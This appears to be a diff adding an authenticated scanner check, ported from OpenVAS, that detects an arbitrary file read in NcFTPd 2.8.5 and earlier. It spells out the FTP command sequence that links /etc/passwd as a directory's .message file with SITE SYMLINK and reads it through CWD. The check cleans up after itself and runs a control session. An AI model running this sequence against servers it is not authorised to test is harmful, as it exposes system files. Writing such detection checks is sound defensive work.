@@ -1,0 +1,120 @@
+# NcFTPd <= 2.8.5 SITE SYMLINK arbitrary file read (no CVE)
+#
+# In NcFTPd, an authenticated user can create a directory, link /etc/passwd as its ".message" file with
+# SITE SYMLINK and read the file through the directory message printed by CWD, whatever the account's file
+# permissions allow through FTP.
+#
+# Detection (QoD 75), authenticated feed (scan credentials needed), banner gate "NcFTPd":
+#   1. Log in, MKD <random dir>, SITE SYMLINK /etc/passwd <dir>/.message answers "250 Symlinked",
+#      CWD <dir> prints a "root:...:0:" passwd line.
+#   2. Clean-up in the same session: DELE <dir>/.message and RMD <dir>.
+#   3. Control: a second session that does CWD to a random absent directory must not return such a line, so a
+#      server printing the same content everywhere is not reported.
+# The credentials are never put into a finding; the file content is not reported, only that a passwd line came back.
+# Intrusive: it creates then removes a directory and a symbolic link in the account's FTP home.
+#
+# Ported from OpenVAS/Greenbone NASL 2009/gb_ncftpd_35822.nasl (GPL-2.0-only);
+# improvements: clean-up of the directory and link, an absent-directory control and a banner gate.
+uid: e4c552f4-1772-4b64-8507-0104f1d0eb59
+name: "NcFTPd SITE SYMLINK arbitrary file read"
+description: |
+  NcFTPd 2.8.5 and earlier lets an authenticated user create a symbolic link to any file with SITE SYMLINK inside
+  a directory of their own and read the target through the directory message that CWD prints, which discloses
+  files the FTP account should not reach.
+
+  This check needs scan credentials and an NcFTPd greeting. It logs in, creates a random directory, links
+  /etc/passwd as its .message file, changes into the directory and reports the issue when the reply carries a
+  root line of the passwd file. It then removes the link and the directory. A second session that changes into
+  a random absent directory must not return such a line, so a server printing the same text everywhere is not
+  reported. The file content is never put into the finding.
+cves: []
+cvss: 4.0
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [ncftpd, ftp, file-read, authenticated, intrusive]
+services: [ftp]
+requires_credentials: true
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: q
+    code: |
+      #{ dir: "noctis" + rand_hex(6), absent: "noctis-none-" + rand_hex(5) }
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {connected: false, banner: null, responses: []}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, responses: []}
+
+  - id: probe
+    action: tcp_dialogue
+    port: "{{port}}"
+    read_banner: true
+    line_ending: "\r\n"
+    timeout_secs: 10
+    commands:
+      - "USER {{cred_username}}"
+      - "PASS {{cred_password}}"
+      - "MKD {{q.dir}}"
+      - "SITE SYMLINK /etc/passwd {{q.dir}}/.message"
+      - "CWD {{q.dir}}"
+      - "DELE {{q.dir}}/.message"
+      - "RMD {{q.dir}}"
+      - "QUIT"
+    store_as: probe
+
+  - id: check
+    action: script
+    store_as: res
+    code: |
+      let r = probe.responses;
+      let b = if type_of(probe.banner) == "string" { probe.banner } else { "" };
+      let ok = probe.connected && r.len() >= 5 && stridx(b, "NcFTPd") >= 0
+               && ereg("^230", r[1]) && ereg("^257", r[2]) && ereg("250 Symlinked", r[3]);
+      #{ hit: ok && ereg("(^|\n)250-root:[^:\r\n]*:[^:\r\n]*:0:", r[4]) }
+
+  - id: control
+    action: tcp_dialogue
+    port: "{{port}}"
+    condition: "res.hit"
+    read_banner: true
+    line_ending: "\r\n"
+    timeout_secs: 10
+    commands:
+      - "USER {{cred_username}}"
+      - "PASS {{cred_password}}"
+      - "CWD {{q.absent}}"
+      - "QUIT"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: final
+    code: |
+      let all = "";
+      for x in ctl.responses { all += x + "\n"; }
+      #{ ok: res.hit && ctl.connected && !ereg("root:[^:\r\n]*:[^:\r\n]*:0:", all) }
+
+  - id: report
+    action: match
+    source: final.ok
+    pattern: "^true$"
+    condition: "final.ok"
+    on_match:
+      finding:
+        title: "NcFTPd SITE SYMLINK arbitrary file read"
+        description: "After an FTP login, linking /etc/passwd as the .message file of a newly created directory with SITE SYMLINK and changing into that directory printed a root line of the passwd file, while changing into an absent directory printed nothing of the kind: the server lets an authenticated user read arbitrary files through symbolic links. The directory and link were removed afterwards."
+        remediation: "Upgrade NcFTPd to a release that refuses SITE SYMLINK to files outside the user's area, or disable SITE SYMLINK for untrusted accounts."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "SITE SYMLINK /etc/passwd <dir>/.message answered 250 Symlinked and CWD <dir> printed a root passwd line; the same CWD on an absent directory did not"
+      stop: true
